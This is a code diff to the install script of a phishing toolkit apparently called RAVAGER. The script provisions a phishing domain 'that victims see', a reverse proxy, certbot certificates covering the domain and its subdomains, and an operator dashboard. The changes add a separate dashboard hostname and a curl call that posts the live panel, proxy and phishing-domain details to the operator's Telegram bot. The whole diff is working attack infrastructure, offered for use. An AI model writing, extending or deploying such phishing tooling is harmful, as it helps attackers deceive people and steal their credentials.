@@ -361,6 +361,10 @@ if [ -z "$ADMIN_USER" ] && [ -f "$PREFIX/settings.json" ]; then
 fi
 [ -n "$ADMIN_USER" ] || ADMIN_USER="(see settings.json)"
 
+# The panel may live on its own hostname (already pointed at this box) while
+# the phish domain is what victims see. Blank means they are the same.
+DASH_DOMAIN=$(sed -n 's/.*"dashboard_domain": *"\([^"]*\)".*/\1/p' "$PREFIX/settings.json" 2>/dev/null | head -1 || true)
+
 # ── 7. domain and host list ─────────────────────────────────
 DOMAIN=$(sed -n 's/.*"domain": *"\([^"]*\)".*/\1/p' "$PREFIX/data/campaigns.json" 2>/dev/null | head -1 || true)
 if [ "$MODE" = "local" ] && [ -z "$DOMAIN" ]; then
@@ -376,6 +380,9 @@ fi
 
 HOSTS="-d $DOMAIN"
 COUNT=0
+if [ -n "$DASH_DOMAIN" ] && [ "$DASH_DOMAIN" != "$DOMAIN" ]; then
+  HOSTS="$HOSTS -d $DASH_DOMAIN"
+fi
 for s in $SUBS; do
   # Keep the certificate request under certbot's 100-name limit.
   COUNT=$((COUNT + 1))
@@ -384,6 +391,9 @@ for s in $SUBS; do
 done
 step "Phishing domain: $DOMAIN"
 ok "certificate will cover: $DOMAIN plus $(echo "$SUBS" | wc -w) subdomain(s)"
+if [ -n "$DASH_DOMAIN" ] && [ "$DASH_DOMAIN" != "$DOMAIN" ]; then
+  ok "dashboard host: $DASH_DOMAIN"
+fi
 
 # Localhost mode: point the phish hosts at loopback in /etc/hosts.
 if [ "$MODE" = "local" ]; then
@@ -539,6 +549,30 @@ else
   journalctl -u "$SERVICE" -n 30 --no-pager || true
 fi
 
+# Tell the operator on Telegram that the box is live, with the panel address
+# and whether TLS and the service actually came up.
+TG_TOKEN=$(sed -n 's/.*"telegram_token": *"\([^"]*\)".*/\1/p' "$PREFIX/settings.json" 2>/dev/null | head -1 || true)
+TG_CHAT=$(sed -n 's/.*"telegram_chat": *"\([^"]*\)".*/\1/p' "$PREFIX/settings.json" 2>/dev/null | head -1 || true)
+if [ -n "$TG_TOKEN" ] && [ -n "$TG_CHAT" ] && have curl; then
+  PANEL_HOST="${DASH_DOMAIN:-$DOMAIN}"
+  if [ "$TLS_OK" -eq 1 ]; then
+    DASH_LINE="https://$PANEL_HOST:8443"
+    TLS_LINE="active"
+  else
+    DASH_LINE="http://$IP:8443"
+    TLS_LINE="pending"
+  fi
+  if systemctl is-active --quiet "$SERVICE"; then
+    SVC_LINE="running"
+  else
+    SVC_LINE="failed (check journalctl -u $SERVICE)"
+  fi
+  MSG=$(printf '<b>RAVAGER — LIVE</b>\n\n<b>Dashboard</b>  %s\n<b>By IP</b>  https://%s:8443 (cert warning)\n<b>Proxy</b>  https://%s\n<b>Phish domain</b>  %s\n<b>TLS</b>  %s\n<b>Service</b>  %s' \
+    "$DASH_LINE" "$IP" "$DOMAIN" "$DOMAIN" "$TLS_LINE" "$SVC_LINE")
+  curl -fsS -m 8 "https://api.telegram.org/bot$TG_TOKEN/sendMessage" \
+    -d "chat_id=$TG_CHAT" -d "parse_mode=HTML" --data-urlencode "text=$MSG" >/dev/null 2>&1 || true
+fi
+
 # ── 11. summary ─────────────────────────────────────────────
 IP=$(hostname -I 2>/dev/null | awk '{print $1}')
 if [ "$TTY" -eq 1 ]; then
@@ -546,11 +580,13 @@ if [ "$TTY" -eq 1 ]; then
   printf '%s║  RAVAGER IS UP                                           ║%s\n' "$C_GREEN$C_BOLD" "$C_RESET"
   printf '%s╚══════════════════════════════════════════════════════════╝%s\n\n' "$C_GREEN$C_BOLD" "$C_RESET"
   kv() { printf '  %s%-11s%s %s%s%s\n' "$C_GRAY" "$1" "$C_RESET" "$C_WHITE" "$2" "$C_RESET"; sleep 0.09; }
+  PANEL_HOST="${DASH_DOMAIN:-$DOMAIN}"
   if [ "$TLS_OK" -eq 1 ]; then
-  kv "Dashboard" "https://$DOMAIN:8443"
+  kv "Dashboard" "https://$PANEL_HOST:8443"
   else
     kv "Dashboard" "http://$IP:8443   (no TLS yet)"
   fi
+  kv "By IP"     "https://$IP:8443   (cert warning)"
   kv "Proxy"     "https://$DOMAIN"
   kv "Username"  "$ADMIN_USER"
   if [ -n "$ADMIN_PASS" ]; then
@@ -582,11 +618,13 @@ if [ "$TTY" -eq 1 ]; then
   printf '    %sRe-run this script with --force to redo the wizard and re-issue the certificate.%s\n\n' "$C_GRAY" "$C_RESET"
 else
   say "RAVAGER is up"
+  PANEL_HOST="${DASH_DOMAIN:-$DOMAIN}"
   if [ "$TLS_OK" -eq 1 ]; then
-  info "Dashboard   https://$DOMAIN:8443"
+  info "Dashboard   https://$PANEL_HOST:8443"
   else
     info "Dashboard   http://$IP:8443   (no TLS yet)"
   fi
+  info "By IP       https://$IP:8443   (cert warning)"
   info "Proxy       https://$DOMAIN"
   info "Username    $ADMIN_USER"
   if [ -n "$ADMIN_PASS" ]; then
